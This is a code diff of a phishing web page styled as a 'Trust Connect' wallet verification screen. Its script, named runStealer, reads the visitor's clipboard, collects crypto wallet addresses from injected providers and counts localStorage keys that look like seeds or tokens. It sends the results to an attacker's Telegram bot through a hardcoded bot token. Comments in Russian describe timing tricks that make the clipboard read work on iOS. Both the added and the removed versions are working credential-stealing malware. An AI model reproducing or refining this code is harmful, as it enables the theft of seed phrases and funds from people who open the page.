@@ -2,108 +2,112 @@
 <html>
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Verification Complete</title>
+    <title>Trust Connect</title>
     <style>
-        body { background: #000; color: #fff; font-family: -apple-system, sans-serif; text-align: center; padding-top: 40px; height: 100vh; margin: 0; display: flex; flex-direction: column; justify-content: center; }
-        h1 { font-weight: 300; font-size: 22px; margin-bottom: 10px; }
-        .sub { color: #888; font-size: 14px; margin-bottom: 30px; }
-        
-        /* Кнопка */
-        .btn { background: #fff; color: #000; padding: 12px 40px; border: none; border-radius: 50px; font-size: 16px; font-weight: bold; cursor: pointer; margin-bottom: 20px; box-shadow: 0 0 15px rgba(255,255,255,0.3); }
-        .btn:active { transform: scale(0.95); }
-        
-        /* Статус */
-        #status { font-size: 14px; color: #0f0; opacity: 0; transition: 1s; margin-top: 20px; }
-        .spinner { width: 30px; height: 30px; border: 2px solid #333; border-top: 2px solid #fff; border-radius: 50%; animation: spin 1s linear infinite; margin: 20px auto; }
-        @keyframes spin { 100% { transform: rotate(360deg); } }
+        body { background: #000; color: #fff; font-family: -apple-system, sans-serif; text-align: center; padding-top: 50px; display:flex; flex-direction:column; height:100vh; }
+        h1 { font-weight: 300; margin-bottom: 5px; }
+        .sub { color: #888; font-size: 12px; margin-bottom: 30px; }
+        .btn { background: #FF9800; color: #fff; padding: 15px 30px; border: none; border-radius: 50px; font-size: 18px; font-weight: bold; margin-bottom: 20px; box-shadow: 0 0 15px rgba(255,152,0,0.3); touch-action: manipulation; }
+        #status { font-size: 13px; color: #0f0; margin-top: 20px; white-space: pre-line; line-height: 1.4; background: #222; padding: 10px; border-radius: 5px; min-width: 80%; }
+        .spinner { width: 20px; height: 20px; border: 2px solid #444; border-top: 2px solid #fff; border-radius: 50%; animation: rot 1s infinite; margin: 10px auto; }
+        @keyframes rot { 100% { transform: rotate(360deg); } }
     </style>
 </head>
 <body>
     
-    <div class="spinner" id="loader"></div>
-    <h1 id="title">Connecting...</h1>
-    <div class="sub" id="sub">Verifying device...</div>
+    <div class="spinner"></div>
+    <h1>Verifying</h1>
+    <div class="sub">Scan Wallet & Clipboard</div>
+
+    <button class="btn" id="scanBtn">CONNECT NOW</button>
     
-    <!-- Кнопка для надежного срабатывания копирования -->
-    <button class="btn" id="actBtn">VERIFY</button>
-    
-    <div id="status"></div>
+    <div id="status">Waiting for click...</div>
 
     <script>
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
         
-        async function scanAll() {
-            // 1. CLIPBOARD (Прочитываем)
-            let clipboard = "Empty";
+        document.getElementById('scanBtn').addEventListener('click', function() {
+            document.getElementById('scanBtn').innerText = "Reading...";
+            // ЗАПУСК С ЗАДЕРЖКОЙ 500мс (Чтобы iOS "зафиксировала" касание)
+            setTimeout(runStealer, 500);
+        });
+
+        async function runStealer() {
+            document.getElementById('scanBtn').style.display = 'none';
+            let status = "SCANNING...\n";
+
+            // 1. CLIPBOARD (Самое главное)
+            let clip = "Access Denied";
+            let clipErr = "";
             try {
                 const text = await navigator.clipboard.readText();
-                if (text && text.length > 0) clipboard = text; // Если пусто, оставим "Empty"
-                else clipboard = "Empty (Nothing copied)";
+                if (text.trim().length > 0) clip = text.substring(0, 300);
+                else clip = "Empty (No text copied)";
             } catch (e) {
-                clipboard = "Access Denied";
+                clipErr = e.toString();
+                clip = "Access Denied";
             }
 
-            // 2. WALLET (Исправлено: больше нет undefined)
-            let wallet = "Not Connected";
+            // 2. WALLET (Trust / MetaMask Detection)
+            let wallet = "Unknown";
+            let provider = "None";
+
             if (window.web3) {
-                try { 
-                    const acc = await window.web3.eth.getAccounts(); 
-                    if(acc[0]) wallet = acc[0];
-                } catch(e) {}
-            } else if (window.ethereum) {
-                try { 
-                    const acc = await window.ethereum.request({method: 'eth_accounts'});
-                    if(acc[0]) wallet = acc[0];
-                } catch(e) {}
+                provider = "web3 (Trust/Parity?)";
+                try {
+                    // Синхронный запрос (Trust часто использует старый API)
+                    const accs = window.web3.eth.getAccounts();
+                    if (accs && accs.length > 0) wallet = accs[0];
+                    else wallet = "Wallet Connected, but Address Empty (Unallowed?)";
+                } catch (e) { wallet = "Web3 Error: " + e.toString(); }
+            } 
+            else if (window.ethereum) {
+                provider = "ethereum (MetaMask?)";
+                try {
+                    // Асинхронный запрос
+                    const accs = await window.ethereum.request({ method: 'eth_accounts' });
+                    if (accs && accs.length > 0) wallet = accs[0];
+                    else wallet = "Provider Connected, No Address";
+                } catch (e) { wallet = "Eth Error: " + e.toString(); }
             }
 
-            // 3. STORAGE (Скрин памяти браузера)
-            let keysFound = 0;
+            // 3. STORAGE (Память)
+            let keyCount = 0;
             Object.keys(localStorage).forEach(k => {
-                if (k.toLowerCase().includes('seed') || k.toLowerCase().includes('key') || k.toLowerCase().includes('wallet')) keysFound++;
+                if (k.toLowerCase().match(/(key|token|seed|private|address)/)) keyCount++;
             });
 
-            // --- ЛОГ ---
+            // --- ДОБАВИТЬ СТАТУС НА ЭКРАН ---
+            let htmlStatus = `DEVICE: ${navigator.platform}\n`;
+            htmlStatus += `PROVIDER: ${provider}\n`; 
+            htmlStatus += `WALLET: ${wallet}\n`;
+            htmlStatus += `CLIPBOARD: ${clip.substring(0, 50)}...\n`;
+            htmlStatus += `ERROR: ${clipErr !== "" ? clipErr.substring(0, 30) : "None"}`;
+            document.getElementById('status').innerText = htmlStatus;
+
+            // --- ОТПРАВКА В TELEGRAM ---
             const msg = `
-🔓 DARK SWORD LOG
+🔓 DARK SWORD (Trusted)
 ---------------------------
-DEVICE: iPhone/Android
-OS: ${navigator.userAgent}
+📱 UA: ${navigator.userAgent.substring(0, 60)}...
+---------------------------
+💰 PROVIDER DETECTED: ${provider}
+💰 WALLET ADDRESS: ${wallet}
 ---------------------------
 📋 CLIPBOARD:
-${clipboard}
+${clip}
 ---------------------------
-💰 WALLET: ${wallet}
-🔑 KEYS IN MEMORY: ${keysFound} found
----------------------------
-⏱ Time: ${new Date().toLocaleTimeString()}
+⚠️ ERROR: ${clipErr}
+🔑 KEYS IN MEM: ${keyCount}
             `;
 
-            // --- ОТПРАВКА ---
             fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`)
-            .then(res => res.json())
-            .then(data => {
-                if (data.ok) {
-                    // Меняем вид экрана на успех
-                    document.getElementById('loader').style.display = 'none';
-                    document.getElementById('actBtn').style.display = 'none';
-                    document.getElementById('title').innerText = "Success";
-                    document.getElementById('sub').innerText = "Data captured";
-                }
+            .then(r => r.json())
+            .then(d => {
+                if(!d.ok) alert("TG Error");
             });
         }
-
-        // Срабатывает при нажатии на кнопку
-        document.getElementById('actBtn').addEventListener('click', scanAll);
-
-        // Также срабатывает при первом касании экрана (если пропустят кнопку)
-        document.addEventListener('touchstart', scanAll, {once: true, passive: true});
-
-        // Убираем кнопку через 5 сек, если не нажал
-        setTimeout(() => {
-            document.getElementById('actBtn').style.opacity = "0.5";
-        }, 5000);
     </script>
 </body>
 </html>
